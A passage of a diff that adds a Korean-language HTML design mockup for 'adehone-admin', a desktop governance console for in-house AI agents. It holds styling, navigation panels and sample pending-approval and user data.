@@ -1,0 +1,1292 @@
+<!DOCTYPE html>
+<html lang="ko">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1.0" />
+<title>adehone-admin — 1차 제안 데스크탑 룩앤필 (Anthropic Design Skill)</title>
+<style>
+  body {
+    margin: 0;
+    padding: 0;
+    background: var(--background, #eef1f5);
+    color: var(--foreground, #1b2028);
+    font-family: "Pretendard", -apple-system, BlinkMacSystemFont, "Apple SD Gothic Neo", "Segoe UI", sans-serif;
+    -webkit-font-smoothing: antialiased;
+  }
+
+  .proposal-root {
+    --p-canvas: #ECEFF3;
+    --p-rail: #F3F5F8;
+    --p-sheet: #FFFFFF;
+    --p-subtle: #F7F8FA;
+    --p-hover: #F0F3F7;
+    --p-border: #DCE1E8;
+    --p-border-soft: #E9EDF2;
+    --p-ink: #1B2028;
+    --p-ink-2: #4A5462;
+    --p-muted: #6E7988;
+    --p-accent: #E85D04;
+    --p-accent-soft: #FFF1E8;
+    --p-accent-ink: #B34400;
+    --p-monolith-bg: #1A1F28;
+    --p-monolith-border: #2B3342;
+    --p-monolith-ink: #F3F5F8;
+    --p-monolith-muted: #9AA5B4;
+    --p-ok: #157347;
+    --p-ok-soft: #E8F6EE;
+    --p-warn: #B45309;
+    --p-warn-soft: #FEF3E2;
+    --p-danger: #C0392B;
+    --p-danger-soft: #FDECEC;
+    --p-info: #1D5EC4;
+    --p-info-soft: #EAF1FC;
+    --p-shadow-shell: 0 12px 32px rgba(20, 28, 40, 0.08), 0 2px 6px rgba(20, 28, 40, 0.04);
+
+    background: var(--p-canvas);
+    color: var(--p-ink);
+    padding: 12px;
+    box-sizing: border-box;
+  }
+
+  .proposal-root[data-mode="dark"] {
+    --p-canvas: #121418;
+    --p-rail: #171A20;
+    --p-sheet: #1C2027;
+    --p-subtle: #222730;
+    --p-hover: #262C36;
+    --p-border: #2E3542;
+    --p-border-soft: #252B36;
+    --p-ink: #ECEFF4;
+    --p-ink-2: #C2C9D4;
+    --p-muted: #8B95A5;
+    --p-accent: #F07B32;
+    --p-accent-soft: #312319;
+    --p-accent-ink: #F7A56E;
+    --p-monolith-bg: #11141A;
+    --p-monolith-border: #2A3140;
+    --p-monolith-ink: #F1F4F8;
+    --p-monolith-muted: #8B95A5;
+    --p-ok: #5BD18B;
+    --p-ok-soft: #172B20;
+    --p-warn: #F0B45A;
+    --p-warn-soft: #2D2415;
+    --p-danger: #F27B72;
+    --p-danger-soft: #321A1B;
+    --p-info: #6DA3F8;
+    --p-info-soft: #182538;
+    --p-shadow-shell: 0 18px 44px rgba(0, 0, 0, 0.48);
+  }
+
+  .proposal-root * { box-sizing: border-box; }
+
+  /* Preview control strip */
+  .meta-bar {
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    gap: 10px;
+    margin-bottom: 10px;
+    padding: 0 2px;
+    font-size: 12px;
+    flex-wrap: wrap;
+  }
+  .meta-bar-title {
+    display: flex;
+    align-items: center;
+    gap: 8px;
+    font-weight: 600;
+    color: var(--p-ink);
+  }
+  .meta-pill {
+    display: inline-flex;
+    align-items: center;
+    padding: 2px 8px;
+    border-radius: 999px;
+    background: var(--p-accent-soft);
+    color: var(--p-accent-ink);
+    font-size: 11px;
+    font-weight: 600;
+  }
+  .meta-controls {
+    display: flex;
+    align-items: center;
+    gap: 6px;
+  }
+  .seg-group {
+    display: inline-flex;
+    background: var(--p-sheet);
+    border: 1px solid var(--p-border);
+    border-radius: 8px;
+    padding: 2px;
+    gap: 2px;
+  }
+  .seg-btn {
+    border: none;
+    background: transparent;
+    color: var(--p-ink-2);
+    font-size: 11px;
+    font-weight: 600;
+    padding: 4px 8px;
+    border-radius: 6px;
+    cursor: pointer;
+    font-variant-numeric: tabular-nums;
+  }
+  .seg-btn.active {
+    background: var(--p-ink);
+    color: var(--p-sheet);
+  }
+  .mode-btn {
+    display: inline-flex;
+    align-items: center;
+    gap: 5px;
+    padding: 5px 9px;
+    border-radius: 8px;
+    border: 1px solid var(--p-border);
+    background: var(--p-sheet);
+    color: var(--p-ink);
+    font-size: 11.5px;
+    font-weight: 500;
+    cursor: pointer;
+  }
+  .mode-btn:hover { background: var(--p-hover); }
+
+  /* Desktop viewport stage: scales cleanly when simulating 1280px/1440px inside chat frame */
+  .stage-viewport {
+    width: 100%;
+    overflow: hidden;
+    border-radius: 16px;
+  }
+  .stage-canvas {
+    transform-origin: top left;
+  }
+
+  /* True Desktop 3-Zone Shell (NEVER collapses to mobile stacked layout) */
+  .shell {
+    display: grid;
+    grid-template-columns: 232px minmax(0, 1fr);
+    background: var(--p-rail);
+    border: 1px solid var(--p-border);
+    border-radius: 16px;
+    box-shadow: var(--p-shadow-shell);
+    overflow: hidden;
+    min-height: 700px;
+    transition: grid-template-columns 0.16s ease;
+  }
+  .shell.rail-collapsed {
+    grid-template-columns: 62px minmax(0, 1fr);
+  }
+
+  /* Left Navigation Rail */
+  .rail {
+    display: flex;
+    flex-direction: column;
+    padding: 14px 10px 12px;
+    border-right: 1px solid var(--p-border-soft);
+    background: var(--p-rail);
+    min-width: 0;
+  }
+  .rail-top {
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    gap: 6px;
+    padding: 2px 6px 12px;
+  }
+  .brand {
+    display: flex;
+    align-items: center;
+    gap: 9px;
+    min-width: 0;
+  }
+  .brand-mark {
+    width: 28px;
+    height: 28px;
+    border-radius: 8px;
+    background: var(--p-accent);
+    color: #fff;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    flex-shrink: 0;
+  }
+  .brand-text { min-width: 0; }
+  .brand-name {
+    font-size: 13.5px;
+    font-weight: 700;
+    letter-spacing: -0.02em;
+    color: var(--p-ink);
+    line-height: 1.15;
+    white-space: nowrap;
+  }
+  .brand-sub {
+    font-size: 10.5px;
+    color: var(--p-muted);
+    white-space: nowrap;
+  }
+  .collapse-btn {
+    width: 24px;
+    height: 24px;
+    border-radius: 6px;
+    border: 1px solid transparent;
+    background: transparent;
+    color: var(--p-muted);
+    display: inline-flex;
+    align-items: center;
+    justify-content: center;
+    cursor: pointer;
+    flex-shrink: 0;
+  }
+  .collapse-btn:hover { background: var(--p-hover); color: var(--p-ink); }
+
+  /* Collapsed desktop rail rules */
+  .shell.rail-collapsed .brand-text,
+  .shell.rail-collapsed .server-card,
+  .shell.rail-collapsed .nav-group-label,
+  .shell.rail-collapsed .nav-label,
+  .shell.rail-collapsed .nav-count,
+  .shell.rail-collapsed .rail-user-text { display: none; }
+  .shell.rail-collapsed .rail-top { flex-direction: column; gap: 8px; padding: 2px 0 12px; }
+  .shell.rail-collapsed .nav-btn { justify-content: center; padding: 9px 0; }
+  .shell.rail-collapsed .rail-footer { justify-content: center; padding: 10px 0 2px; }
+
+  /* Anchored Dark Monolith Card */
+  .server-card {
+    margin: 0 4px 12px;
+    padding: 11px 12px;
+    border-radius: 11px;
+    background: var(--p-monolith-bg);
+    border: 1px solid var(--p-monolith-border);
+    color: var(--p-monolith-ink);
+  }
+  .server-card-head {
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    font-size: 11.5px;
+    font-weight: 600;
+  }
+  .server-live {
+    display: inline-flex;
+    align-items: center;
+    gap: 5px;
+    font-size: 11px;
+    color: #5BD18B;
+    font-weight: 500;
+  }
+  .pulse-dot { width: 6px; height: 6px; border-radius: 50%; background: #5BD18B; }
+  .server-meta {
+    margin-top: 8px;
+    display: grid;
+    grid-template-columns: 1fr 1fr;
+    gap: 6px;
+    padding-top: 8px;
+    border-top: 1px solid rgba(255,255,255,0.08);
+    font-size: 10.5px;
+    color: var(--p-monolith-muted);
+  }
+  .server-meta strong {
+    display: block;
+    color: var(--p-monolith-ink);
+    font-weight: 600;
+    font-variant-numeric: tabular-nums;
+    margin-top: 1px;
+  }
+
+  .nav-group-label {
+    padding: 9px 9px 4px;
+    font-size: 11px;
+    font-weight: 600;
+    color: var(--p-muted);
+  }
+  .nav-btn {
+    width: 100%;
+    display: flex;
+    align-items: center;
+    gap: 9px;
+    padding: 8px 9px;
+    border-radius: 8px;
+    border: 1px solid transparent;
+    background: transparent;
+    color: var(--p-ink-2);
+    font-size: 12.5px;
+    font-weight: 500;
+    text-align: left;
+    cursor: pointer;
+    margin-bottom: 2px;
+  }
+  .nav-btn:hover { background: var(--p-hover); color: var(--p-ink); }
+  .nav-btn.active {
+    background: var(--p-sheet);
+    border-color: var(--p-border);
+    color: var(--p-ink);
+    font-weight: 600;
+  }
+  .nav-btn svg { width: 15px; height: 15px; flex-shrink: 0; color: var(--p-muted); }
+  .nav-btn.active svg { color: var(--p-accent); }
+  .nav-count {
+    margin-left: auto;
+    padding: 1px 7px;
+    border-radius: 999px;
+    font-size: 11px;
+    font-weight: 600;
+    font-variant-numeric: tabular-nums;
+    background: var(--p-accent-soft);
+    color: var(--p-accent-ink);
+  }
+  .nav-count.neutral { background: var(--p-subtle); color: var(--p-muted); }
+
+  .rail-footer {
+    margin-top: auto;
+    padding: 10px 6px 2px;
+    border-top: 1px solid var(--p-border-soft);
+    display: flex;
+    align-items: center;
+    gap: 8px;
+    font-size: 12px;
+  }
+  .avatar {
+    width: 28px;
+    height: 28px;
+    border-radius: 8px;
+    background: var(--p-subtle);
+    border: 1px solid var(--p-border);
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    font-size: 11px;
+    font-weight: 700;
+    color: var(--p-ink);
+    flex-shrink: 0;
+  }
+
+  /* Main Governance Sheet */
+  .sheet {
+    background: var(--p-sheet);
+    display: flex;
+    flex-direction: column;
+    min-width: 0;
+  }
+
+  /* Desktop Top Breadcrumb + Header */
+  .sheet-header {
+    padding: 16px 24px 13px;
+    border-bottom: 1px solid var(--p-border-soft);
+    display: flex;
+    align-items: flex-end;
+    justify-content: space-between;
+    gap: 16px;
+  }
+  .sheet-title {
+    margin: 0;
+    font-size: 19px;
+    font-weight: 700;
+    letter-spacing: -0.025em;
+    color: var(--p-ink);
+    line-height: 1.25;
+  }
+  .sheet-desc {
+    margin: 3px 0 0;
+    font-size: 12.5px;
+    color: var(--p-muted);
+  }
+  .header-actions {
+    display: flex;
+    align-items: center;
+    gap: 8px;
+    flex-shrink: 0;
+  }
+
+  /* 4-Column Desktop Telemetry Ribbon */
+  .telemetry-ribbon {
+    display: grid;
+    grid-template-columns: repeat(4, minmax(0, 1fr));
+    border-bottom: 1px solid var(--p-border-soft);
+    background: var(--p-subtle);
+  }
+  .telemetry-cell {
+    padding: 10px 18px;
+    border-right: 1px solid var(--p-border-soft);
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    gap: 8px;
+  }
+  .telemetry-cell:last-child { border-right: none; }
+  .telemetry-label {
+    display: inline-flex;
+    align-items: center;
+    gap: 6px;
+    font-size: 12px;
+    color: var(--p-ink-2);
+    font-weight: 500;
+    white-space: nowrap;
+  }
+  .telemetry-val {
+    font-size: 15px;
+    font-weight: 700;
+    font-variant-numeric: tabular-nums;
+    color: var(--p-ink);
+    white-space: nowrap;
+  }
+  .telemetry-val.accent { color: var(--p-accent); }
+
+  /* Toolbar */
+  .toolbar {
+    padding: 10px 24px;
+    border-bottom: 1px solid var(--p-border-soft);
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    gap: 12px;
+  }
+  .search-wrap {
+    position: relative;
+    width: 320px;
+    max-width: 45%;
+  }
+  .search-wrap svg {
+    position: absolute;
+    left: 10px;
+    top: 50%;
+    transform: translateY(-50%);
+    width: 14px;
+    height: 14px;
+    color: var(--p-muted);
+  }
+  .search-input {
+    width: 100%;
+    height: 32px;
+    padding: 0 10px 0 30px;
+    border-radius: 8px;
+    border: 1px solid var(--p-border);
+    background: var(--p-sheet);
+    color: var(--p-ink);
+    font-size: 12.5px;
+    font-family: inherit;
+  }
+  .search-input:focus { outline: 2px solid var(--p-accent); outline-offset: -1px; }
+  .filter-chips { display: flex; align-items: center; gap: 6px; }
+  .chip {
+    display: inline-flex;
+    align-items: center;
+    gap: 5px;
+    height: 28px;
+    padding: 0 10px;
+    border-radius: 7px;
+    border: 1px solid var(--p-border);
+    background: var(--p-sheet);
+    color: var(--p-ink-2);
+    font-size: 12px;
+    font-weight: 500;
+    cursor: pointer;
+    white-space: nowrap;
+  }
+  .chip svg { width: 13px; height: 13px; }
+  .chip:hover { background: var(--p-hover); }
+  .chip.active {
+    border-color: var(--p-ink);
+    background: var(--p-ink);
+    color: var(--p-sheet);
+  }
+
+  /* Split Desktop Workspace: Center Ledger + Right Inspector */
+  .workspace {
+    display: grid;
+    grid-template-columns: minmax(0, 1fr) 330px;
+    flex: 1;
+    min-height: 490px;
+  }
+  .workspace.single-col {
+    grid-template-columns: minmax(0, 1fr);
+  }
+  .ledger-pane {
+    overflow-x: auto;
+    border-right: 1px solid var(--p-border-soft);
+  }
+  .workspace.single-col .ledger-pane { border-right: none; }
+
+  table.ledger {
+    width: 100%;
+    border-collapse: collapse;
+    font-size: 12.5px;
+  }
+  table.ledger th {
+    text-align: left;
+    padding: 9px 14px;
+    font-size: 11.5px;
+    font-weight: 600;
+    color: var(--p-muted);
+    background: var(--p-subtle);
+    border-bottom: 1px solid var(--p-border);
+    white-space: nowrap;
+  }
+  table.ledger td {
+    padding: 10px 14px;
+    border-bottom: 1px solid var(--p-border-soft);
+    vertical-align: middle;
+  }
+  table.ledger tbody tr { cursor: pointer; }
+  table.ledger tbody tr:hover td { background: var(--p-hover); }
+  table.ledger tbody tr.selected td { background: var(--p-accent-soft); }
+  table.ledger tbody tr.selected td:first-child { box-shadow: inset 3px 0 0 var(--p-accent); }
+
+  /* Orca-inspired Inline Status-Prefixed Text */
+  .status-inline {
+    display: inline-flex;
+    align-items: center;
+    gap: 6px;
+    font-size: 12px;
+    font-weight: 600;
+    white-space: nowrap;
+  }
+  .status-inline svg { width: 14px; height: 14px; flex-shrink: 0; }
+  .st-pending { color: var(--p-warn); }
+  .st-active { color: var(--p-ok); }
+  .st-revoked { color: var(--p-danger); }
+  .st-locked { color: var(--p-danger); }
+  .st-info { color: var(--p-info); }
+  .st-muted { color: var(--p-muted); }
+
+  .entity-primary {
+    display: flex;
+    align-items: center;
+    gap: 7px;
+    font-weight: 600;
+    color: var(--p-ink);
+    white-space: nowrap;
+  }
+  .entity-primary svg { width: 14px; height: 14px; flex-shrink: 0; }
+  .entity-sub {
+    font-size: 11.5px;
+    color: var(--p-muted);
+    margin-top: 2px;
+    padding-left: 21px;
+    white-space: nowrap;
+  }
+  .mono-id {
+    font-family: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace;
+    font-size: 11.5px;
+    color: var(--p-ink-2);
+  }
+  .num { font-variant-numeric: tabular-nums; }
+
+  /* Right Inspector Pane */
+  .inspector {
+    padding: 18px 20px;
+    background: var(--p-subtle);
+    display: flex;
+    flex-direction: column;
+    gap: 14px;
+    min-width: 0;
+  }
+  .inspector-head { padding-bottom: 12px; border-bottom: 1px solid var(--p-border); }
+  .inspector-name {
+    font-size: 15.5px;
+    font-weight: 700;
+    letter-spacing: -0.015em;
+    color: var(--p-ink);
+    margin: 6px 0 2px;
+  }
+  .inspector-sub { font-size: 12px; color: var(--p-muted); }
+
+  .kv-list { display: flex; flex-direction: column; gap: 9px; font-size: 12px; }
+  .kv-row { display: flex; justify-content: space-between; gap: 10px; align-items: baseline; }
+  .kv-key { color: var(--p-muted); flex-shrink: 0; }
+  .kv-val { color: var(--p-ink); font-weight: 500; text-align: right; }
+
+  .purpose-box {
+    padding: 10px 12px;
+    border-radius: 8px;
+    background: var(--p-sheet);
+    border: 1px solid var(--p-border);
+    font-size: 12px;
+    line-height: 1.55;
+    color: var(--p-ink-2);
+  }
+  .purpose-label {
+    font-size: 11px;
+    font-weight: 600;
+    color: var(--p-muted);
+    margin-bottom: 5px;
+  }
+
+  .code-viewer {
+    padding: 10px 12px;
+    border-radius: 8px;
+    background: var(--p-monolith-bg);
+    color: #DCE4F0;
+    font-family: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace;
+    font-size: 11px;
+    line-height: 1.55;
+    overflow-x: auto;
+    white-space: pre;
+  }
+
+  .inspector-actions {
+    margin-top: auto;
+    padding-top: 12px;
+    border-top: 1px solid var(--p-border);
+    display: flex;
+    flex-direction: column;
+    gap: 8px;
+  }
+  .btn-primary {
+    height: 34px;
+    padding: 0 14px;
+    border-radius: 8px;
+    border: none;
+    background: var(--p-accent);
+    color: #fff;
+    font-size: 12.5px;
+    font-weight: 600;
+    cursor: pointer;
+    display: inline-flex;
+    align-items: center;
+    justify-content: center;
+    gap: 6px;
+  }
+  .btn-primary:hover { filter: brightness(0.95); }
+  .btn-secondary {
+    height: 32px;
+    padding: 0 12px;
+    border-radius: 8px;
+    border: 1px solid var(--p-border);
+    background: var(--p-sheet);
+    color: var(--p-ink);
+    font-size: 12px;
+    font-weight: 500;
+    cursor: pointer;
+    display: inline-flex;
+    align-items: center;
+    justify-content: center;
+    gap: 6px;
+  }
+  .btn-secondary:hover { background: var(--p-hover); }
+  .btn-danger {
+    height: 32px;
+    padding: 0 12px;
+    border-radius: 8px;
+    border: 1px solid var(--p-danger);
+    background: var(--p-danger-soft);
+    color: var(--p-danger);
+    font-size: 12px;
+    font-weight: 600;
+    cursor: pointer;
+    display: inline-flex;
+    align-items: center;
+    justify-content: center;
+    gap: 6px;
+  }
+  .btn-row { display: grid; grid-template-columns: 1fr 1fr; gap: 8px; }
+
+  .toast {
+    display: none;
+    padding: 8px 11px;
+    border-radius: 8px;
+    background: var(--p-ok-soft);
+    color: var(--p-ok);
+    font-size: 12px;
+    font-weight: 600;
+    align-items: center;
+    gap: 6px;
+  }
+  .toast.show { display: flex; }
+
+  /* SettingsGroup Desktop Row Layout (max 720px per docs/architecture.md §4.6) */
+  .settings-wrap {
+    padding: 24px;
+    max-width: 768px;
+  }
+  .settings-group {
+    border: 1px solid var(--p-border);
+    border-radius: 10px;
+    background: var(--p-sheet);
+    overflow: hidden;
+  }
+  .settings-row {
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    gap: 20px;
+    padding: 14px 18px;
+    border-bottom: 1px solid var(--p-border-soft);
+  }
+  .settings-row:last-child { border-bottom: none; }
+  .settings-row-title { font-size: 13px; font-weight: 600; color: var(--p-ink); }
+  .settings-row-desc { font-size: 12px; color: var(--p-muted); margin-top: 2px; }
+  .num-input {
+    width: 84px;
+    height: 32px;
+    border-radius: 7px;
+    border: 1px solid var(--p-border);
+    background: var(--p-subtle);
+    color: var(--p-ink);
+    padding: 0 10px;
+    text-align: right;
+    font-size: 13px;
+    font-variant-numeric: tabular-nums;
+  }
+</style>
+</head>
+<body>
+<div class="proposal-root" id="root" data-mode="light">
+  <div class="meta-bar">
+    <div class="meta-bar-title">
+      <span class="meta-pill">1차 제안 (데스크탑 전용)</span>
+      <span>Anthropic Design Skill 적용안: 3단 수평 거버넌스 콘솔 (데스크탑 반응형)</span>
+    </div>
+    <div class="meta-controls">
+      <div class="seg-group" role="group" aria-label="데스크탑 해상도 시뮬레이션">
+        <button type="button" class="seg-btn" data-width="1120">1120px (좁은 창)</button>
+        <button type="button" class="seg-btn active" data-width="1280">1280px (표준)</button>
+        <button type="button" class="seg-btn" data-width="1440">1440px (와이드)</button>
+      </div>
+      <button type="button" class="mode-btn" id="modeToggle">
+        <svg width="13" height="13" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M12 3a6 6 0 0 0 9 9 9 9 0 1 1-9-9Z"/></svg>
+        <span id="modeLabel">다크 모드</span>
+      </button>
+    </div>
+  </div>
+
+  <div class="stage-viewport" id="viewport">
+    <div class="stage-canvas" id="stageCanvas">
+      <div class="shell" id="shell">
+        <!-- Left Rail -->
+        <aside class="rail">
+          <div class="rail-top">
+            <div class="brand">
+              <div class="brand-mark" aria-hidden="true">
+                <svg width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"/><path d="m9 12 2 2 4-4"/></svg>
+              </div>
+              <div class="brand-text">
+                <div class="brand-name">adehone-admin</div>
+                <div class="brand-sub">사내 AI 에이전트 거버넌스</div>
+              </div>
+            </div>
+            <button type="button" class="collapse-btn" id="railToggle" title="사이드바 접기/펼치기" aria-label="사이드바 접기/펼치기">
+              <svg width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><rect x="3" y="3" width="18" height="18" rx="2"/><line x1="9" y1="3" x2="9" y2="21"/></svg>
+            </button>
+          </div>
+
+          <div class="server-card">
+            <div class="server-card-head">
+              <span>사내 관리 서버</span>
+              <span class="server-live"><span class="pulse-dot"></span>정상 운영</span>
+            </div>
+            <div class="server-meta">
+              <div>마스터 키<strong>mk-2026-01</strong></div>
+              <div>허가증 유효<strong>24시간</strong></div>
+            </div>
+          </div>
+
+          <div class="nav-group-label">접근 통제</div>
+          <button type="button" class="nav-btn active" data-view="pending" title="승인 대기">
+            <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><circle cx="12" cy="12" r="9"/><path d="M12 7v5l3 2"/></svg>
+            <span class="nav-label">승인 대기</span>
+            <span class="nav-count" id="pendingBadge">3</span>
+          </button>
+          <button type="button" class="nav-btn" data-view="users" title="사용자 관리">
+            <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M16 21v-2a4 4 0 0 0-4-4H6a4 4 0 0 0-4 4v2"/><circle cx="9" cy="7" r="4"/><path d="M22 21v-2a4 4 0 0 0-3-3.87"/><path d="M16 3.13a4 4 0 0 1 0 7.75"/></svg>
+            <span class="nav-label">사용자 관리</span>
+            <span class="nav-count neutral">142</span>
+          </button>
+
+          <div class="nav-group-label">콘텐츠 통제</div>
+          <button type="button" class="nav-btn" data-view="skills" title="스킬 거버넌스">
+            <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M21 16V8a2 2 0 0 0-1-1.73l-7-4a2 2 0 0 0-2 0l-7 4A2 2 0 0 0 3 8v8a2 2 0 0 0 1 1.73l7 4a2 2 0 0 0 2 0l7-4A2 2 0 0 0 21 16z"/><path d="m3.29 7 8.71 5 8.71-5"/><path d="M12 22V12"/></svg>
+            <span class="nav-label">스킬 거버넌스</span>
+            <span class="nav-count neutral">28</span>
+          </button>
+          <button type="button" class="nav-btn" data-view="audit" title="감사 로그">
+            <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M14 2H6a2 2 0 0 0-2 2v16a2 2 0 0 0 2 2h12a2 2 0 0 0 2-2V8z"/><path d="M14 2v6h6"/><path d="M16 13H8"/><path d="M16 17H8"/></svg>
+            <span class="nav-label">감사 로그</span>
+          </button>
+
+          <div class="nav-group-label">운영</div>
+          <button type="button" class="nav-btn" data-view="settings" title="정책 설정">
+            <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><circle cx="12" cy="12" r="3"/><path d="M19.4 15a1.65 1.65 0 0 0 .33 1.82l.06.06a2 2 0 1 1-2.83 2.83l-.06-.06a1.65 1.65 0 0 0-1.82-.33 1.65 1.65 0 0 0-1 1.51V21a2 2 0 1 1-4 0v-.09A1.65 1.65 0 0 0 9 19.4a1.65 1.65 0 0 0-1.82.33l-.06.06a2 2 0 1 1-2.83-2.83l.06-.06a1.65 1.65 0 0 0 .33-1.82 1.65 1.65 0 0 0-1.51-1H3a2 2 0 1 1 0-4h.09A1.65 1.65 0 0 0 4.6 9a1.65 1.65 0 0 0-.33-1.82l-.06-.06a2 2 0 1 1 2.83-2.83l.06.06a1.65 1.65 0 0 0 1.82.33H9a1.65 1.65 0 0 0 1-1.51V3a2 2 0 1 1 4 0v.09a1.65 1.65 0 0 0 1 1.51 1.65 1.65 0 0 0 1.82-.33l.06-.06a2 2 0 1 1 2.83 2.83l-.06.06a1.65 1.65 0 0 0-.33 1.82V9c.26.6.85 1 1.51 1H21a2 2 0 1 1 0 4h-.09c-.66 0-1.25.4-1.51 1z"/></svg>
+            <span class="nav-label">정책 설정</span>
+          </button>
+
+          <div class="rail-footer">
+            <div class="avatar">정훈</div>
+            <div class="rail-user-text" style="min-width:0">
+              <div style="font-weight:600;color:var(--p-ink);white-space:nowrap;overflow:hidden;text-overflow:ellipsis">정훈 (시스템 관리자)</div>
+              <div style="font-size:11px;color:var(--p-muted)">쿠키 세션, 유휴 28분 남음</div>
+            </div>
+          </div>
+        </aside>
+
+        <!-- Main Governance Sheet -->
+        <section class="sheet">
+          <header class="sheet-header">
+            <div>
+              <h1 class="sheet-title" id="viewTitle">가입 승인 대기</h1>
+              <p class="sheet-desc" id="viewDesc">신청자의 소속 부서와 사용 목적을 확인한 뒤 승인 또는 반려 사유를 기록합니다.</p>
+            </div>
+            <div class="header-actions" id="headerActions"></div>
+          </header>
+
+          <div class="telemetry-ribbon">
+            <div class="telemetry-cell">
+              <span class="telemetry-label">
+                <svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="var(--p-warn)" stroke-width="2.2"><circle cx="12" cy="12" r="9"/><path d="M12 7v5l3 2"/></svg>
+                승인 대기
+              </span>
+              <span class="telemetry-val accent" id="statPending">3건</span>
+            </div>
+            <div class="telemetry-cell">
+              <span class="telemetry-label">
+                <svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="var(--p-ok)" stroke-width="2.2"><path d="M22 11.08V12a10 10 0 1 1-5.93-9.14"/><path d="m9 11 3 3L22 4"/></svg>
+                활성 사용자
+              </span>
+              <span class="telemetry-val">138명</span>
+            </div>
+            <div class="telemetry-cell">
+              <span class="telemetry-label">
+                <svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="var(--p-info)" stroke-width="2.2"><rect x="3" y="11" width="18" height="11" rx="2"/><path d="M7 11V7a5 5 0 0 1 10 0v4"/></svg>
+                암호화 스킬
+              </span>
+              <span class="telemetry-val">28개</span>
+            </div>
+            <div class="telemetry-cell">
+              <span class="telemetry-label">
+                <svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="var(--p-danger)" stroke-width="2.2"><circle cx="12" cy="12" r="9"/><path d="m4.9 4.9 14.2 14.2"/></svg>
+                차단된 버전
+              </span>
+              <span class="telemetry-val">1건</span>
+            </div>
+          </div>
+
+          <div class="toolbar" id="toolbar">
+            <div class="search-wrap">
+              <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><circle cx="11" cy="11" r="8"/><path d="m21 21-4.3-4.3"/></svg>
+              <input class="search-input" id="searchInput" type="search" placeholder="아이디, 이름, 부서 또는 스킬 이름으로 필터" />
+            </div>
+            <div class="filter-chips" id="filterChips"></div>
+          </div>
+
+          <div class="workspace" id="workspace">
+            <div class="ledger-pane" id="ledgerPane">
+              <table class="ledger">
+                <thead id="tableHead"></thead>
+                <tbody id="tableBody"></tbody>
+              </table>
+            </div>
+            <aside class="inspector" id="inspector"></aside>
+          </div>
+        </section>
+      </div>
+    </div>
+  </div>
+</div>
+
+<script>
+  const ICONS = {
+    pending: '<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2"><circle cx="12" cy="12" r="9"/><path d="M12 7v5l3 2"/></svg>',
+    active: '<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2"><path d="M22 11.08V12a10 10 0 1 1-5.93-9.14"/><path d="m9 11 3 3L22 4"/></svg>',
+    revoked: '<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2"><circle cx="12" cy="12" r="9"/><path d="m4.9 4.9 14.2 14.2"/></svg>',
+    locked: '<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2"><rect x="3" y="11" width="18" height="11" rx="2"/><path d="M7 11V7a5 5 0 0 1 10 0v4"/></svg>',
+    script: '<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2"><polyline points="4 17 10 11 4 5"/><line x1="12" y1="19" x2="20" y2="19"/></svg>',
+    key: '<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2"><circle cx="7.5" cy="15.5" r="5.5"/><path d="m21 2-9.6 9.6"/><path d="m15.5 7.5 3 3L22 7l-3-3"/></svg>',
+    alert: '<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2"><polygon points="7.86 2 16.14 2 22 7.86 22 16.14 16.14 22 7.86 22 2 16.14 2 7.86 7.86 2"/><line x1="12" y1="8" x2="12" y2="12"/><line x1="12" y1="16" x2="12.01" y2="16"/></svg>',
+    check: '<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2"><path d="M20 6 9 17l-5-5"/></svg>'
+  };
+
+  const DATA = {
+    pending: [
+      { id: "usr_p1", loginId: "minji.seo", name: "서민지", dept: "플랫폼보안팀", requestedAt: "오늘 16:42", terms: "2026-12-v1", purpose: "사내 API 게이트웨이 취약점 점검용 공유 스킬 검증 및 연계 버전 사용 신청합니다.", status: "PENDING" },
+      { id: "usr_p2", loginId: "hyunwoo.park", name: "박현우", dept: "코어결제팀", requestedAt: "오늘 15:18", terms: "2026-12-v1", purpose: "정산 배치 리팩터링 및 팀 표준 리뷰 스킬 설치를 위해 사용 승인을 요청합니다.", status: "PENDING" },
+      { id: "usr_p3", loginId: "yujin.cho", name: "조유진", dept: "데이터인프라팀", requestedAt: "어제 18:05", terms: "2026-12-v1", purpose: "SQL 마이그레이션 검토 스킬 게시 및 데이터 파이프라인 자동화 개발.", status: "PENDING" }
+    ],
+    users: [
+      { id: "usr_u1", loginId: "alice.kim", name: "김서연", dept: "플랫폼개발팀", status: "ACTIVE", role: "일반 사용자", devices: "MacBook Pro (macOS 15)", lastSeen: "2분 전", lease: "23시간 남음", appVer: "1.2.0" },
